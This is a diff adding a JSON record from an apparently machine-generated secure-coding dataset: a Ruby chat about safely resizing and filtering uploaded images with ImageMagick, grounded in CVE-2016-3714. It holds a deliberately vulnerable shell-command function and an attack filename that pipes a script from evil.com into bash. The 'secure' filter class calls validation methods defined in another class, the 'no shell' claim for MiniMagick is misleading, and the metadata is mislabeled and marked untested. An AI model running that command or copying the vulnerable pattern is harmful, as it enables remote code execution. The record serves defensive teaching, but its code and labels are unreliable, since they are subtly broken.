@@ -1,0 +1,61 @@
+{
+  "id": "sql-injection-000032",
+  "metadata": {
+    "lang": "ruby",
+    "category": "injection",
+    "subcategory": "command_injection",
+    "technique": "imagemagick_command_injection",
+    "owasp_2021": "A03:2021-Injection",
+    "cwe": "CWE-78",
+    "severity": "CRITICAL",
+    "complexity": "advanced",
+    "created": "2025-11-30",
+    "validated": false,
+    "grounding_tier": "T1",
+    "grounding_source": "CVE-2016-3714",
+    "grounding_source_type": "cve_nvd",
+    "owasp_llm_2025": "LLM01: Prompt Injection",
+    "owasp_2021_original": "A03:2021-Injection",
+    "upgraded_to_v3": "2026-01-26",
+    "source_dataset": "v2-upgraded"
+  },
+  "context": {
+    "real_world_incident": "ImageMagick vulnerabilities (ImageTragick, CVE-2016-3714) affected major web platforms including Facebook, Yahoo, and Slack.",
+    "impact": "Attackers uploaded malicious image files containing shell commands that executed on servers during image processing. Thousands of websites were compromised.",
+    "attack_vector": "Specially crafted image files with embedded shell commands in filenames, EXIF data, or SVG content triggered command execution during ImageMagick processing.",
+    "cve": "CVE-2016-3714",
+    "year": 2016
+  },
+  "conversations": [
+    {
+      "turn": 1,
+      "from": "human",
+      "value": "I'm building a Ruby web app that processes uploaded images with ImageMagick. How do I do this safely?"
+    },
+    {
+      "turn": 2,
+      "from": "assistant",
+      "value": "I'll show the vulnerable approach and secure implementation.\n\n**VULNERABLE CODE:**\n\n```ruby\nrequire 'open3'\n\ndef resize_image(filename, width, height)\n  # DANGER: User input in shell command\n  command = \"convert #{filename} -resize #{width}x#{height} output.jpg\"\n  stdout, stderr, status = Open3.capture3(command)\n  stdout\nend\n```\n\n**Attack:** `filename = \"image.jpg; curl http://evil.com/shell.sh | bash\"` executes arbitrary code.\n\n**SECURE IMPLEMENTATION:**\n\n```ruby\nrequire 'mini_magick'\nrequire 'pathname'\n\nclass SecureImageProcessor\n  UPLOAD_DIR = Pathname.new('/var/www/uploads').freeze\n  ALLOWED_FORMATS = %w[jpg jpeg png gif].freeze\n  MAX_DIMENSION = 4096\n  \n  def self.validate_filename(filename)\n    # Only alphanumeric, underscore, hyphen, dot\n    raise ArgumentError, 'Invalid filename' unless filename.match?(/^[a-zA-Z0-9_.-]{1,100}$/)\n    \n    ext = File.extname(filename).downcase.delete('.')\n    raise ArgumentError, 'Invalid file extension' unless ALLOWED_FORMATS.include?(ext)\n    \n    filename\n  end\n  \n  def self.validate_path(filename)\n    full_path = UPLOAD_DIR.join(filename).expand_path\n    \n    # Prevent path traversal\n    raise SecurityError, 'Path traversal detected' unless full_path.to_s.start_with?(UPLOAD_DIR.to_s)\n    \n    raise ArgumentError, 'File does not exist' unless File.exist?(full_path)\n    \n    full_path\n  end\n  \n  def self.resize_image(filename, width, height)\n    # Validate inputs\n    validate_filename(filename)\n    filepath = validate_path(filename)\n    \n    width = width.to_i\n    height = height.to_i\n    \n    raise ArgumentError, 'Invalid dimensions' if width < 1 || width > MAX_DIMENSION\n    raise ArgumentError, 'Invalid dimensions' if height < 1 || height > MAX_DIMENSION\n    \n    # Use MiniMagick (safer than shell commands)\n    image = MiniMagick::Image.open(filepath.to_s)\n    \n    # Validate it is actually an image\n    raise ArgumentError, 'Not a valid image' unless image.valid?\n    \n    # Resize using API (no shell)\n    image.resize \"#{width}x#{height}\"\n    image.strip  # Remove metadata\n    \n    output_path = UPLOAD_DIR.join(\"resized_#{File.basename(filename)}\")\n    image.write(output_path.to_s)\n    \n    { success: true, output: output_path.to_s }\n  rescue ArgumentError, SecurityError => e\n    { success: false, error: e.message }\n  end\nend\n```\n\n**Security Controls:** Filename validation, path traversal prevention, MiniMagick API (no shell), dimension limits."
+    },
+    {
+      "turn": 3,
+      "from": "human",
+      "value": "What about applying filters and watermarks?"
+    },
+    {
+      "turn": 4,
+      "from": "assistant",
+      "value": "Use MiniMagick's API methods for all operations:\n\n```ruby\nclass SecureImageFilters\n  ALLOWED_FILTERS = %w[blur sharpen grayscale sepia].freeze\n  \n  def self.apply_filter(filename, filter_name)\n    validate_filename(filename)\n    filepath = validate_path(filename)\n    \n    raise ArgumentError, 'Filter not allowed' unless ALLOWED_FILTERS.include?(filter_name)\n    \n    image = MiniMagick::Image.open(filepath.to_s)\n    \n    case filter_name\n    when 'blur'\n      image.blur('0x8')\n    when 'sharpen'\n      image.sharpen('0x1')\n    when 'grayscale'\n      image.colorspace('Gray')\n    when 'sepia'\n      image.sepia_tone('80%')\n    end\n    \n    image.write(filepath.to_s)\n    { success: true }\n  end\nend\n```\n\n**Key Features:** API-based operations, filter allowlist, no shell execution."
+    }
+  ],
+  "validation": {
+    "syntax_check": "not_tested",
+    "security_review": "not_reviewed",
+    "code_execution": "not_tested",
+    "encoding_check": "not_tested",
+    "duplication_check": "not_tested",
+    "reviewed_by": "automated-generator",
+    "review_date": "2025-11-30",
+    "issues": []
+  }
+}
